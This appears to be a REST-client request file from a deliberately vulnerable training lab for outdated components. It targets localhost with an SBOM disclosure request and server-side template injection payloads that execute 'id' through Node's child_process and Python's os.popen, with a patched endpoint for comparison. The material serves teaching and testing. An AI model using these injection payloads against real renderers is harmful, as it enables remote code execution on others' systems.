@@ -1,0 +1,29 @@
+### A06 — Vulnerable & Outdated Components
+### Simulates report-renderer@1.2.3 with a templating-RCE CVE.
+
+@host = 127.0.0.1:3000
+
+### SBOM disclosure
+GET http://{{host}}/a06/sbom HTTP/1.1
+Host: {{host}}
+
+### Template injection -> RCE via the vulnerable renderer
+POST http://{{host}}/a06/render HTTP/1.1
+Host: {{host}}
+Content-Type: application/json
+
+{"template":"hello {{ process.mainModule.require('child_process').execSync('id').toString() }}"}
+
+### Python equivalent on :5000 — same shape, eval-based RCE
+POST http://127.0.0.1:5000/a06/render HTTP/1.1
+Host: 127.0.0.1:5000
+Content-Type: application/json
+
+{"template":"hello {{ __import__('os').popen('id').read() }}"}
+
+### Patched — escaped renderer rejects expressions
+POST http://{{host}}/a06/patched/render HTTP/1.1
+Host: {{host}}
+Content-Type: application/json
+
+{"template":"hello {{ process.mainModule.require('child_process').execSync('id').toString() }}"}
